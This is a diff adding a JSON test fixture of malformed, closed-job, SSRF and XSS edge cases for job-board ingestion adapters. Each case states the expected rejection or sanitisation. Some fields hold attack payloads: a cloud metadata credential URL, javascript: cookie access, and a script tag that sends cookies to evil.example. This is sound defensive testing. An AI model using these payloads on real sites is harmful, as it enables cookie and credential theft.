@@ -1,0 +1,100 @@
+{
+  "schema_version": "1.0.0",
+  "description": "Deterministic malformed, closed, expired, XSS, and SSRF edge-case fixtures for ATS discovery adapters.",
+  "cases": [
+    {
+      "id": "malformed_truncated_json",
+      "ats_type": "greenhouse",
+      "expected_behavior": "return_parse_error_without_panic",
+      "raw_body": "{\"jobs\": [{\"id\": 123, \"title\": \"Broken"
+    },
+    {
+      "id": "malformed_wrong_root_type",
+      "ats_type": "lever",
+      "expected_behavior": "return_parse_error_expected_array",
+      "raw_body": "{\"unexpected\": \"object_instead_of_array\"}"
+    },
+    {
+      "id": "closed_and_removed_greenhouse",
+      "ats_type": "greenhouse",
+      "expected_behavior": "mark_missing_or_closed_no_active_jobs",
+      "raw_body": {
+        "jobs": [],
+        "meta": {
+          "total": 0
+        }
+      }
+    },
+    {
+      "id": "closed_ashby_unlisted",
+      "ats_type": "ashby",
+      "expected_behavior": "classify_publication_status_closed_or_skip",
+      "raw_body": {
+        "apiVersion": "1",
+        "jobs": [
+          {
+            "id": "ashby-closed-01",
+            "title": "Closed Engineering Intern",
+            "employmentType": "Intern",
+            "location": "Bengaluru",
+            "isListed": false,
+            "publishedAt": "2026-08-01T00:00:00Z",
+            "jobUrl": "https://jobs.ashbyhq.com/example/ashby-closed-01",
+            "applyUrl": "https://jobs.ashbyhq.com/example/ashby-closed-01/application",
+            "descriptionPlain": "Applications are closed."
+          }
+        ]
+      }
+    },
+    {
+      "id": "unsafe_ssrf_application_url",
+      "ats_type": "greenhouse",
+      "expected_behavior": "reject_non_https_or_private_ip_url",
+      "raw_body": {
+        "jobs": [
+          {
+            "id": 999901,
+            "title": "SSRF Metadata Trap Intern",
+            "updated_at": "2026-12-01T10:00:00Z",
+            "location": {"name": "Remote"},
+            "absolute_url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+            "content": "<p>Apply now</p>"
+          },
+          {
+            "id": 999902,
+            "title": "Javascript Scheme Trap Intern",
+            "updated_at": "2026-12-01T10:00:00Z",
+            "location": {"name": "Remote"},
+            "absolute_url": "javascript:alert(document.cookie)",
+            "content": "<p>Apply now</p>"
+          }
+        ]
+      }
+    },
+    {
+      "id": "xss_and_missing_title",
+      "ats_type": "lever",
+      "expected_behavior": "skip_empty_title_and_sanitize_html_xss",
+      "raw_body": [
+        {
+          "id": "lever-missing-title",
+          "text": "   ",
+          "categories": {"commitment": "Intern", "location": "Bengaluru"},
+          "hostedUrl": "https://jobs.lever.co/example/lever-missing-title",
+          "applyUrl": "https://jobs.lever.co/example/lever-missing-title/apply",
+          "description": "<p>Valid body but blank title</p>",
+          "descriptionPlain": "Valid body but blank title"
+        },
+        {
+          "id": "lever-xss-desc",
+          "text": "Backend Intern",
+          "categories": {"commitment": "Intern", "location": "Bengaluru"},
+          "hostedUrl": "https://jobs.lever.co/example/lever-xss-desc",
+          "applyUrl": "https://jobs.lever.co/example/lever-xss-desc/apply",
+          "description": "<p>Go &amp; PostgreSQL</p><script>fetch('https://evil.example/steal?c='+document.cookie)</script><img src=x onerror=alert(1)>",
+          "descriptionPlain": "Go & PostgreSQL"
+        }
+      ]
+    }
+  ]
+}
